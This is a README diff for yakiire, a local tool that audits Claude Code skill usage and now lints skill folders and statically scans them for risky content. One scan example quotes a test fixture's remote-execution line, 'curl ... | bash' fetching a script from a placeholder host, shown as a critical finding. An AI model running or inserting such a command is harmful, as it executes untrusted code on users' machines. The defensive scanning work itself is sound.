@@ -2,7 +2,7 @@
 
 Which Claude Code skills do you actually use, and which have you never touched?
 
-yakiire reads the session files that Claude Code already keeps on your machine and tells you. The commands below only read: they write nothing, install nothing into Claude Code and send nothing anywhere. The one part that writes, and only to its own folder, is the optional, experimental [hook collector](#experimental-the-hook-collector): `init` creates the folder with collection off, and no event is recorded until you run `enable`. (`top` and `unused` are top-level commands. The group `telemetry` is for the optional collector (`init`, `enable`, `disable`, `hooks`, `status`) and also keeps `top` and `unused` under their old names. Nothing leaves your machine.)
+yakiire reads the session files that Claude Code already keeps on your machine and tells you. It can also check a skill folder against the format rules (`lint`) and look for risky content in one before you install it (`scan`). The commands below only read: they write nothing, install nothing into Claude Code and send nothing anywhere. There are two exceptions, both asked for by name. `lint check` writes a report file if you pass `--output` and records the run in a local database if you pass `--record`. And the optional, experimental [hook collector](#experimental-the-hook-collector) writes to its own folder: `init` creates the folder with collection off, and no event is recorded until you run `enable`. (`top` and `unused` are top-level commands. The group `telemetry` is for the optional collector (`init`, `enable`, `disable`, `hooks`, `status`) and also keeps `top` and `unused` under their old names. Nothing leaves your machine. yakiire opens no connection of its own. With `lint check --claude-validate` it starts Claude Code's own `claude` program, and what that does is its own matter.)
 
 > **Pre-release (version 0.0.0).** Claude Code only. Python 3.12 or newer. Tested in CI on Linux (Python 3.12 and 3.13) and macOS (Python 3.13); Windows has not been tried. Not affiliated with or endorsed by Anthropic.
 
@@ -19,6 +19,18 @@ yakiire top --all
 That gives you three commands: `yakiire`, its short alias `yk`, and `yakiire-hook` (used only by the experimental collector below). `python -m yakiire` works too. If `yakiire` is not found afterwards, run `uv tool update-shell` and open a new terminal. To upgrade after pulling changes run `uv tool install --reinstall .`; to remove it run `uv tool uninstall yakiire`.
 
 ## What it does
+
+The commands, with the words of `yakiire --help`:
+
+| command | what it does |
+|---|---|
+| `yakiire top` | Skills ranked by use, from Claude Code's own session files (or the hook spool). |
+| `yakiire unused` | Skills that are available but were not used in the window: candidates to switch off. |
+| `yakiire telemetry` | The experimental hook collector: init, enable, disable, hooks and status. top and unused, which are read-only and write nothing, also work under this name. |
+| `yakiire scan` | Checks on a skill folder. |
+| `yakiire lint` | Check a skill against the format rules. |
+
+`top` and `unused` read your session files and say what you used. `lint` and `scan` read the skill folders you name and say what is in them; they need no session file.
 
 A *skill* here is a folder with a `SKILL.md` file. yakiire looks in three places: your own skills in `<config>/skills/`, the `skills/` folder of each installed plugin (named `plugin:skill`), and any folder you pass with `--skills-dir` (for example a project's `.claude/skills`). `<config>` is `~/.claude`, or `$CLAUDE_CONFIG_DIR` if you set it.
 
@@ -94,11 +106,116 @@ It keeps the skills found on disk that you typed in the window and the model nei
 ### A fingerprint for a skill folder
 
 ```
-$ yakiire scan hash path/to/a-skill
-0d8c954531fba4fdb1789419a00aaf445af1bc30c948030eb9ec6251d456ee44  (1 files, 53 bytes)
+$ yakiire scan hash tests/fixtures/skills/plug-skill
+82eade7c336e1f42af082eaa87cdee60597be58c4b20c611872bb086a8e8d53a  (1 files, 264 bytes)
+# exit status 0
 ```
 
+(This one is a real run on a skill folder committed under `tests/fixtures/`, from the root of a clone; so are the examples in the next two sections. The last line of such a block, `# exit status N`, is the status the command ended with, not output.)
+
 The hash covers the regular files of the folder (sorted by path, with the execute bit; hidden files included; no line-ending changes). yakiire reimplements the folder-hash algorithm of Uber's open-source ADR (`adr-skill-sha256-v1`) from its documented behaviour (see `NOTICE`); its output has not been compared with ADR's own tool, so do not assume the two give equal hashes. Symlinks and special files inside the folder are skipped (a symlink given as the path itself is followed), and a note on stderr says how many and names the first three; `--json` reports `symlinks_skipped` and `special_skipped`. So the hash identifies content; it does not prove a folder is untampered, and `--verify` refuses a folder that has any symlink or special file (a change behind a link would still verify) unless you pass `--allow-links` to verify the regular files only. File boundaries are not length-framed, and empty directories and file modes other than the execute bit are not part of it (see [SECURITY.md](SECURITY.md)). Use it to compare a copy with an original you control. `--files` lists what was hashed (`x` marks an executable file; file names with control characters or backslashes are shown as escapes such as `\x1b`, `\n` and `\\`; it has no effect with `--json`), `--json` gives a machine-readable result, and `--verify HASH` exits 1 on a mismatch or a refusal (with `--json`, `verified` is `false` for a mismatch and `null` for a refusal, which also carries `"refused": "links_not_covered"`). It refuses more than 10,000 files, 20 MiB for one file or 100 MiB in total.
+
+### Check a skill folder
+
+```
+$ yakiire lint check tests/fixtures/skills/plug-skill --tier core
+tests/fixtures/skills/plug-skill/SKILL.md:1:1: warn SK-WF-003 no error-recovery section with a table of failures and fixes [blocking at core]
+tests/fixtures/skills/plug-skill/SKILL.md:8:1: warn SK-WF-001 step 1: no soft-verify cue [blocking at core]
+tests/fixtures/skills/plug-skill/SKILL.md:8:1: warn SK-WF-002 step 1: no concrete command [blocking at core]
+1 skill, 0 errors, 3 warnings, 0 infos; blocking 3; gate FAIL (tier core)
+# exit status 1
+```
+
+```
+$ yakiire lint check tests/fixtures/skills/plug-skill
+tests/fixtures/skills/plug-skill/SKILL.md:1:1: warn SK-WF-003 no error-recovery section with a table of failures and fixes
+tests/fixtures/skills/plug-skill/SKILL.md:8:1: warn SK-WF-001 step 1: no soft-verify cue
+tests/fixtures/skills/plug-skill/SKILL.md:8:1: warn SK-WF-002 step 1: no concrete command
+1 skill, 0 errors, 3 warnings, 0 infos; blocking 0; gate PASS (tier domain)
+# exit status 0
+```
+
+`yakiire lint check PATH...` checks skill folders against 46 format rules (the Agent Skills format, the limits Claude Code documents, and rules of this project) and says whether they pass a gate. `PATH` is a skill folder, a folder named `skills`, a plugin root or a repository: lint walks down to the skills, finds the skill file by its name in any letter case (`skill.md` is found, and rule `SK-LAY-001` says it must be `SKILL.md`), and skips the folders `.git`, `node_modules` and `.venv` (by exactly that name) and `__pycache__`. `yakiire lint rules` lists the rules (`--tag @spec` keeps the rules with one tag; `--format json` or `--json` prints them as JSON), `yakiire lint explain SK-WF-002` says why one exists with an example that fails and one that passes, and `yakiire lint stages PATH...` shows how much each skill loads at its three stages (the listing line every session carries, the body when it runs, the files read on demand) without running any rule.
+
+| command | what it does |
+|---|---|
+| `yakiire lint check PATH...` | Check skills against the 46 format rules and say whether they pass the gate. |
+| `yakiire lint rules` | List the rules with their severity, the tier they block at and their tags. |
+| `yakiire lint explain RULE_ID` | Say why a rule exists, what fails and passes it, and how to fix it. |
+| `yakiire lint stages PATH...` | Show how much each skill loads at its three stages; no rule is run. |
+
+**What passes.** Every finding is an `error`, a `warn` or an `info`. An error always blocks; an info never does; a warn blocks from the tier its rule names upward, the `BLOCKS-AT` column of `yakiire lint rules`. `--tier domain` (the default) therefore blocks on errors only, `--tier core` also on the warn rules that name `core`, and `--tier always-on` on those that name `always-on` too. The last line of the report says it: `gate PASS` means that no finding blocks at the tier you asked for. It does not mean that the skill works, is well written or is safe: lint reads the files and never runs the skill, and the warnings that do not block at your tier are still printed and counted. The two examples above are one skill: at the default tier its three warnings do not block, so it passes, and at `--tier core` they do, so it fails.
+
+**What it reads, and what it never does.** `lint` reads the files under each `PATH`: `SKILL.md` (at most 1 MiB, its frontmatter block at most 64 KiB), the other files that its rules look at (references and scripts the body names, MCP configuration files, a plugin's `.claude-plugin/plugin.json`) and the `yakiire-lint.toml` it finds. Every file goes through a reader that does not follow a link at the file's own name, refuses a pipe or a device, and checks the size before it reads. `lint` never runs or imports what it reads, never evaluates it either, and makes no network connection. The one exception is `--claude-validate` (`--no-claude-validate` is the default): it starts Claude Code's own `claude plugin validate <plugin root> --json` for each plugin root, and `claude --version`. That is another program, and yakiire does not control what it does; if `claude` is missing, silent or answers something unexpected, a note says rule `SK-EXT-001` was skipped and the result is not marked partial.
+
+**What it writes.** Nothing, unless you ask. `--output FILE` writes the report to that file instead of printing it: the file is private (mode 0600), replaced atomically, a link or a folder as the destination is refused, standard output stays empty and standard error says `note: report written to FILE`. `--record` (`--no-record` is the default) records the run in the SQLite database `yakiire.db` of the state folder (`--home`, else `$YAKIIRE_HOME`, else `~/.yakiire`; the folder is created, with mode 0700, only then, and the database file takes the mode your umask gives). What is stored of a skill (the message and the hint of a finding, the strings in its data, the name of the skill) goes through the redaction helper and is cut to 80 characters first. `--home` without `--record` is a usage error.
+
+**Settings.** `--target` (repeat it) names the clients the skills must work with: `claude-code` and `agent-skills` by default, and `claude-ai`, `codex`, `gemini`, `cursor` and `opencode`; a rule that is stricter for one target is as strict as the strictest one chosen. `--select` runs only a rule id, a prefix of rule ids that stops at a hyphen (`SK-FM` for the rules `SK-FM-001` and on) or a tag (`@spec`); `--ignore RULE` leaves a warn or info rule out and works at tier domain only. A file `yakiire-lint.toml` (the nearest one, searching upward from the first `PATH`, at most 64 KiB; `--config FILE` names one instead) can set `tier`, `targets` and `ignore`; a flag on the command line wins, and the file's `ignore` is dropped, with a note, at any other tier.
+
+**Suppressing a finding.** A warn finding is silenced by a comment in the skill, on one line: `<!-- yakiire:ignore SK-WF-002 reason="user-facing summary, no command" -->` (a rule id, and a reason of 3 to 200 characters). A comment broken over two lines suppresses nothing: rule `SK-CFG-001` reports it as malformed and the finding stays. An error is never suppressed, and at `--tier always-on` nothing is.
+
+**Output, notes and exit status.** The text report is one line for each finding, `<file>:<line>:<col>: <severity> <rule> <message>`, an indented `hint:` line when the rule has one, and a last line that counts them; a warn that blocks at your tier ends with `[blocking at core]` and a silenced one with `[suppressed]`. The text is cut after `--max-findings` findings (200; the last line still counts all of them). `--json` (the same as `--format json`) prints one JSON document with every finding (schema `yakiire.lint-report/1`; it has a `generated_at` time stamp, so two runs differ in that field). Standard output holds the report and nothing else: every note goes to standard error and starts with `note: `, and every refusal starts with `error: `.
+
+| exit status | meaning |
+|---|---|
+| 0 | the gate passes and the coverage is complete |
+| 1 | a gate fails: with the default `--fail-on blocking` some skill has a finding that blocks at the tier; `--fail-on error` fails on any error finding at any tier, `--fail-on warn` on any warn or error finding |
+| 2 | a usage error: no `PATH`, a path that does not exist or starts with a hyphen, no `SKILL.md` found under it, an unknown tier, target or rule, a bad `yakiire-lint.toml`, an `--output` that is refused, `--home` without `--record`; also an unexpected exception, which prints `error: internal error (TypeName)` and nothing else |
+| 3 | the coverage is partial, so the result may be missing findings: a link that leaves the repository was not followed (`SK-LAY-003`), a `skills` folder with more than 500 skill folders, a run longer than 60 seconds, more than 10,000 findings for one skill, or a rule that failed to run |
+
+When the gate fails and the coverage is partial, the status is 1, not 3. `--fail-on` changes only the exit status, never the `gate` in the JSON report.
+
+### Scan a skill
+
+```
+$ yakiire scan skill tests/fixtures/security/f02-curlbash
+skill demo  folder_hash 8250908da2550d16b0e55c6e0ee0024b21d6d2552875fcbc2b052f4348343312  (2 files, 136 bytes)
+DO_NOT_INSTALL  score 63 (HIGH)  scan_status fail  complete yes  risk R3  mode static  ruleset 1.0.0
+scripts/install.sh:2:1  critical  SCAN-EXEC-001  remote script execution                              conf 0.9  +58.5  curl -s https://x.example/i.sh | bash
+SKILL.md:1:1            medium    SCAN-DOC-001   scripts use the network, SKILL.md never mentions it  conf 0.5  +5.0
+# exit status 1
+```
+
+```
+$ yakiire scan skill tests/fixtures/security/f01-clean
+skill demo  folder_hash 6cf57afd081f7810623fbd7ed2c348c585126aa3d29162311f74d8722ff8a6b9  (1 files, 87 bytes)
+SAFE  score 0 (LOW)  scan_status pass  complete yes  risk R0  mode static  ruleset 1.0.0
+# exit status 0
+```
+
+`yakiire scan skill PATH...` looks inside skill folders for what a static look can see: hidden text, instructions that override the user's, remote script execution, credential reads and sends, hooks and shell access in the frontmatter, MCP configuration, binaries and archives. It applies 36 static rules of ruleset 1.0.0 (`yakiire scan rules` lists them, `yakiire scan explain SCAN-EXEC-001` shows what one detects, its regular expressions and its examples). Each finding is worth its severity (critical 50, high 25, medium 10, low 5) times its confidence, and times 1.3 when it sits in an executable component; the findings of one rule count in full, by a half, by a quarter, and then not at all, the largest first, so a new finding never lowers the score. The score is 0 to 100: 0 to 20 is `SAFE`, 21 to 50 is `CAUTION`, 51 and above is `DO_NOT_INSTALL` (at least 51 with a critical finding and at least 21 with a high one). The risk class `R0` to `R3` is `R3` when some finding is high or critical (or when there are scripts and a finding shows what they do).
+
+| command | what it does |
+|---|---|
+| `yakiire scan hash PATH` | Print the content hash of a skill folder (regular files only; not tamper evidence). |
+| `yakiire scan skill PATH...` | Scan skill folders for hidden text, injected instructions, remote execution and credential reads. |
+| `yakiire scan plugin PATH...` | Scan plugin folders: the whole tree as a plugin, and each skills/NAME folder as a skill. |
+| `yakiire scan text [FILE]` | Scan a text with the eight text rules: standard input, or FILE when one is given. |
+| `yakiire scan rules` | List the static scan rules, with severity, confidence and where each one looks. |
+| `yakiire scan explain RULE` | Explain one scan rule: what it detects and how, its regexes, its examples. |
+
+**What SAFE means.** A `SAFE` result (a `scan_status` of `pass`) means that the 36 rules found nothing in what they could read: no static finding. It does not mean that the skill is safe. Exit status 0 means even less, since a `CAUTION` result exits 0 by default. The scan is static, it works with regular expressions and a walk of the Python syntax tree, and [SECURITY.md](SECURITY.md) lists what it cannot see.
+
+**What it reads, and what it never does.** The scan reads every regular file in the folder, one at a time, through the safe reader (which, for a scan, also checks on the open file that it is the one that was listed), and decides from the first 512 bytes what each one is. Text is scanned. An image or a PDF (by its magic number) is not inspected. A known-bad binary or archive (an ELF, Mach-O or PE file, a zip, gzip, tar or `.pyc` file) is reported (`SCAN-AST-002`) and never opened further. A link or a special file (a pipe, a socket, a device) is never followed or opened and is reported (`SCAN-AST-003`). Three kinds of file are reported (`SCAN-AST-004`) and make the scan incomplete: a file over 8 MiB, a file that is not UTF-8 or holds a NUL byte (neither is scanned), and a Python file over 256 KiB (it is not parsed into a syntax tree; the pattern rules still read it). The scan never runs or imports what it reads, and never compiles it either; it uses no network and calls no model. It writes nothing: there is no `--output`, `--record`, `--baseline` or `--tier`; to keep a report, redirect standard output. The folder is hashed first, as `scan hash` does, and the bytes of each file are held against that hash, so a file that changes while it is scanned is reported and not scanned.
+
+**Output.** Text: a line that says what was scanned (kind, name, folder hash, files and bytes), a line with the result (`SAFE`, `CAUTION` or `DO_NOT_INSTALL`, the score, `scan_status`, whether the scan is `complete` and why not, the risk class, the mode and the ruleset), then one line for each finding: place, severity, rule, message, confidence, the points it adds, and an excerpt of at most 80 characters that has been through the redaction helper, with `<` and `>` escaped (a secret-shaped string shows as `<redacted>`). `--json` (or `--format json`) prints one compact JSON object for each folder on a line of its own (schema `yakiire.security.scan-report/1`, keys sorted, a `report_sha256` and no time stamp, so the same folder scanned twice from the same place prints the same bytes). Standard output holds the results; standard error holds `error: ...` lines and the note `reason: partial_coverage`.
+
+| exit status | meaning |
+|---|---|
+| 0 | no result reaches `--fail-on`, and every file was read |
+| 1 | some folder's band reaches `--fail-on`: `do-not-install` by default, so a `CAUTION` result still exits 0 unless you pass `--fail-on caution` |
+| 2 | a usage error, a path that cannot be scanned (the other paths are still scanned and printed; an empty `PATH` is one: write `.` for the working folder), or an unexpected exception (`error: internal error (TypeName)` and nothing else) |
+| 3 | nothing reaches `--fail-on` but some scan was incomplete: a file over a limit, a tree that is too large, or the 60 seconds a scan may take (`reason: partial_coverage` on standard error); an incomplete scan is `scan_status fail` in the report even when its band is `SAFE` |
+
+The precedence is 2, then 1, then 3, then 0. `scan text` has its own: 0 for a clean and complete text, 1 for any finding, 3 for an incomplete scan with no finding, 2 for a usage error or a file that cannot be read.
+
+**A plugin.** `yakiire scan plugin PATH...` scans the whole tree as a plugin (manifest, hooks, code components, MCP files) and then each skill folder of it as a skill; the result is the worst band of them all, and the scan is complete only if all of them are. The skills of a plugin are the folders directly below its `skills` folder (matched in any letter case) that hold a `SKILL.md` (in any letter case), without a leading dot, the first 500 by name. `lint` finds the skills of a plugin by different rules, on purpose: it matches `skills` exactly and follows a link whose real path stays inside the repository, while `scan` never follows a link, reports it (`SCAN-AST-003`) and lists no skill behind it. A plugin with a linked skill folder, or a folder spelled `Skills`, can therefore give two different lists.
+
+**A text.** `yakiire scan text [FILE]` runs the eight text rules (override phrases, hidden characters, concealment, whitespace padding, base64 blobs, external instructions, a credential file, a secret-shaped string) on standard input or on `FILE`. It reads at most 4 x `--max-chars` + 4 bytes (`--max-chars` is 1,048,576 by default); a text over the limit, or one that is not UTF-8, is not scanned at all (never a prefix of it) and the scan is incomplete. `--surface code` reads the text as code instead of prose.
+
+**Comments that allow a finding.** A suppression comment has to sit on one line (see `lint` above). The scan lets exactly that one-line grammar through when it looks for long hidden HTML comments, and nothing else: a comment broken over two lines is no allow-list and `SCAN-INJ-003` reports it.
+
+**A folder you do not trust.** Scan it with the `yakiire` command (or `yk`) from outside the folder: `yakiire scan skill path/to/folder`. Do not run `python -m yakiire` from inside it: Python puts the current folder first on its import path, so a file in it named `yakiire/`, `typer.py` or `json.py` would run with your rights before yakiire starts. The console script does not do that.
 
 ## Related: Claude Code's own `/skill-doctor`
 
@@ -112,9 +229,11 @@ Claude Code has a built-in `/skill-doctor` (its documentation says version 2.1.2
 - whether `settings.json` in your config directory and `.claude/settings.local.json` in the folder you run it from exist (to say so in a note; the second file is never opened);
 - the plugin registry (`plugins/installed_plugins.json`) and the names of the skill folders in your own `skills/`, in each installed plugin (at the path the registry records) and in any `--skills-dir`. They check that a `SKILL.md` exists but never read it. A folder the registry names is read wherever it points (an absolute path, or one relative to the folder you run from), and a symlinked skill folder is followed. The output names the skills and plugins it lists, including private ones and ones never used: check it before pasting it anywhere.
 
+`lint check` and the `scan` commands read the folders you name (and, for `lint`, a `yakiire-lint.toml`); they read no session file and no `settings.json`. What each one reads, and what `lint check --output` and `--record` write, is in [Check a skill folder](#check-a-skill-folder) and [Scan a skill](#scan-a-skill); the `scan` commands write nothing at all. The names and paths they print are escaped as described below, and the excerpt of a scan finding is cut to 80 characters and passed through the redaction helper, which does not catch every secret ([SECURITY.md](SECURITY.md) says which).
+
 Message text, tool inputs and results, arguments and working directories are never copied into any output. Skill names must look like names (ASCII letters and digits, `.`, `_`, `-`, starting with a letter or digit, each part up to 64 characters, with an optional `plugin:` prefix); anything else, including names with accented or non-Latin letters, is shown as `invalid:<hash>` (that covers names the model sent and the spool: a typed command whose name has characters outside letters, digits and `. _ - :` is not counted, and a skill folder on disk whose name does not look like a name is not listed: `unreadable` counts it, with a note). A secret that happens to look like a name would be shown as it is; see [SECURITY.md](SECURITY.md). One note does print a path: when a session file or folder cannot be opened or listed, it names the first three, relative to the sessions folder and with control characters escaped. Claude Code names a project's folder after its working directory, so check that line before pasting the output anywhere. The `scanning` line and the note about `settings.json` also print the path of your config directory (with control characters escaped).
 
-Results go to stdout. `scanning...` and every `note:` line go to stderr, so `--json` is one clean JSON document you can pipe. With `--json` the notes are not printed; the same facts are fields (for example `transcript_files_read`, `eval_excluded`, `unreadable_files`, `symlinks_skipped`, `special_skipped`, `oldest_session_file` and, for the spool, `spool_capped`), except that a spool which began inside the window, the names of files that could not be opened, a missing `settings.json`, a project `settings.local.json` and the count of zero rows (count the rows yourself) have no field. `unused` prints its own `showing N of M` line under the table, on stdout; `top` prints its line on stderr. With `--json`, `top` sets `truncated` to true when `--limit` cut the list, and `skills_total` counts every row before it, or with `--only` the rows the filter kept (`unused` has `truncated` and `never_used` instead). `top --by agent|user` adds `by` after `window_days` (it is left out of the default and of an explicit `--by usage` without `--all`, so a missing `by` means `usage`); `top --all` also adds `by`, `available` and the inventory fields of `unused --json` (`switched_off`, `switched_off_skills`, `plugins_read`, `plugins_disabled`, `disabled_plugin_skills`, `unreadable`, `settings_readable`, `skills_dirs_without_skills`) and an `origin` on every row (`null` for a name that is not among the skills found). The default `top --json` has none of these. On exit 2 `top` and `unused` print nothing on stdout (the message is on stderr), so a pipeline should check the exit code. `top` prints `(no skill invocations in the window)` on stdout when nothing was used, even when `--all` listed zero rows; a `--skills-dir` that does not exist or holds no skills gives a note and exit 0. A closed pipe (`yakiire ... | head`) ends the program quietly, as it does any Unix tool (a shell with `pipefail` then reports status 141), and the `note:` lines not yet printed are lost with it. Exit codes: 0 success; 2 for a usage or configuration problem (an unknown option, a missing `--config-dir` or `--projects-dir`, a state directory that was never initialised); 1 for a failed check (`hooks verify`, `scan hash --verify`), a refused hash (including a path that cannot be listed) or an operating-system error such as a state directory that cannot be written.
+Results go to stdout. `scanning...` and every `note:` line go to stderr, so `--json` is one clean JSON document you can pipe. With `--json` the notes are not printed; the same facts are fields (for example `transcript_files_read`, `eval_excluded`, `unreadable_files`, `symlinks_skipped`, `special_skipped`, `oldest_session_file` and, for the spool, `spool_capped`), except that a spool which began inside the window, the names of files that could not be opened, a missing `settings.json`, a project `settings.local.json` and the count of zero rows (count the rows yourself) have no field. `unused` prints its own `showing N of M` line under the table, on stdout; `top` prints its line on stderr. With `--json`, `top` sets `truncated` to true when `--limit` cut the list, and `skills_total` counts every row before it, or with `--only` the rows the filter kept (`unused` has `truncated` and `never_used` instead). `top --by agent|user` adds `by` after `window_days` (it is left out of the default and of an explicit `--by usage` without `--all`, so a missing `by` means `usage`); `top --all` also adds `by`, `available` and the inventory fields of `unused --json` (`switched_off`, `switched_off_skills`, `plugins_read`, `plugins_disabled`, `disabled_plugin_skills`, `unreadable`, `settings_readable`, `skills_dirs_without_skills`) and an `origin` on every row (`null` for a name that is not among the skills found). The default `top --json` has none of these. On exit 2 `top` and `unused` print nothing on stdout (the message is on stderr), so a pipeline should check the exit code. `top` prints `(no skill invocations in the window)` on stdout when nothing was used, even when `--all` listed zero rows; a `--skills-dir` that does not exist or holds no skills gives a note and exit 0. A closed pipe (`yakiire ... | head`) ends the program quietly, as it does any Unix tool (a shell with `pipefail` then reports status 141), and the `note:` lines not yet printed are lost with it. Exit codes: 0 success; 2 for a usage or configuration problem (an unknown option, a missing `--config-dir` or `--projects-dir`, a state directory that was never initialised); 1 for a failed check (`hooks verify`, `scan hash --verify`), a refused hash (including a path that cannot be listed) or an operating-system error such as a state directory that cannot be written. `lint` and `scan` end with 0, 1, 2 or 3, and the numbers mean something else there: see their sections above.
 
 ## Limits you should know
 
@@ -128,6 +247,11 @@ Results go to stdout. `scanning...` and every `note:` line go to stderr, so `--j
 - **It does not tell you whether a skill helped**, or whether it is safe to switch one off.
 - **Large histories use memory.** The rows for skill calls and typed commands are held in memory while the files are read (a synthetic file made of nothing but skill calls took about 5 times its size), and with 256 or more session files in the window yakiire starts up to 8 worker processes.
 - Custom commands you wrote yourself are not in the "available" list, but a typed one that expands into a skill or prompt is counted by `top`.
+- **`lint` and `scan` are static.** They read files and never run them, so what a skill does when it runs and its text does not show is not found. A `gate PASS` or a `SAFE` result means no finding, not that the skill is good or safe. The scan works with regular expressions and a walk of the Python syntax tree; [SECURITY.md](SECURITY.md) lists what it cannot see, among other things that its reader of the frontmatter is not YAML (seven forms of a key escape it) and that base64 is decoded only to a depth of 2.
+- **A limit makes a result partial, never a quiet pass.** A file over 8 MiB, a Python file over 256 KiB, a scan or a lint run that takes longer than 60 seconds, a link that leaves the repository, more than 500 skill folders in one `skills` folder and more than 10,000 findings each end in exit status 3 (or in 1, when something else failed) with a note on stderr or `complete no: ...` in the report.
+- **The pattern rules flag some harmless text.** `curl -f -s URL` is read as a form upload (`SCAN-NET-001`), `curl URL | python3 -m json.tool` as running a download (`SCAN-EXEC-001`, critical), and a note that starts with the letters `MZ` as a Windows executable (`SCAN-AST-002`). Tests pin these; they are not fixed in this version.
+- **`lint` and `scan` list a plugin's skills by different rules**, on purpose (see [Scan a skill](#scan-a-skill)), and a folder you do not trust is scanned from outside it with the `yakiire` command, never with `python -m yakiire` from inside it.
+- **Not built yet:** `yakiire doctor`; a `config.yaml` settings file; an install gate that would decide from a policy and a scan whether a skill may be installed; storing scan results (`scan --record`, `scan --output`) and the security events that go with them; a baseline of accepted findings and `--tier` for `scan`; an adapter that would add the result of the third-party scanner SkillSpector to the report (its `external` field is always `null` for now); and the statistics helpers that give a confidence interval for a count. `lint` and `scan` work without any of them.
 
 ## Experimental: the hook collector
 
